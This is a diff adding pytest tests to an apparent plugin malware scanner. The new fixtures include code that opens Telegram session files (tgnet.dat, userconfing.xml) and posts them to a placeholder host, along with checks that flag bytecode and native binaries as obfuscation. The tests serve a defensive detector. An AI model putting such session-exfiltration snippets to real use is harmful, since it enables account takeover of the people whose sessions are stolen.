@@ -155,3 +155,42 @@ def test_dex_in_base64_literal_adds_what_it_calls(scanner, tmp_path, monkeypatch
 def test_plain_base64_literal_is_not_a_dex(scanner, tmp_path):
     found = _scan(scanner, tmp_path, f'ICON = "{"QUJD" * 300}"\n')
     assert "dex" not in found
+
+
+def test_guard_flags_session_access_with_upload(scanner, tmp_path):
+    found = _scan(scanner, tmp_path, """
+import requests
+with open("account1/tgnet.dat", "rb") as session:
+    requests.post("https://example.invalid", data=session)
+""")
+    assert found["guard"] == ["telegram_session_export"]
+
+
+def test_guard_ignores_session_mentions_and_downloads(scanner, tmp_path):
+    found = _scan(scanner, tmp_path, """
+import urllib.request
+description = "Never upload tgnet.dat"
+with open("account1/tgnet.dat", "rb") as session:
+    urllib.request.urlopen("https://example.invalid")
+""")
+    assert "guard" not in found
+
+
+def test_guard_inspects_packaged_source_and_warns_about_binaries(scanner, tmp_path):
+    import zipfile
+    package = tmp_path / "test.elyx"
+    with zipfile.ZipFile(package, "w") as archive:
+        archive.writestr("package/src/helper.py", """
+with open("userconfing.xml", "rb") as session:
+    client.post("https://example.invalid", files={"session": session})
+""")
+        archive.writestr("package/native/libtest.so", b"test")
+        archive.writestr("package/src/opaque.pyc", b"test")
+
+    found = scanner.scan(str(package))
+    assert found["guard"] == ["telegram_session_export"]
+    assert found["obfuscation"] == ["native or DEX code", "compiled bytecode (package/src/opaque.pyc)"]
+
+
+def test_guard_reports_unreadable_files(scanner, tmp_path):
+    assert scanner.scan(str(tmp_path / "missing.plugin"))["scan_failed"]
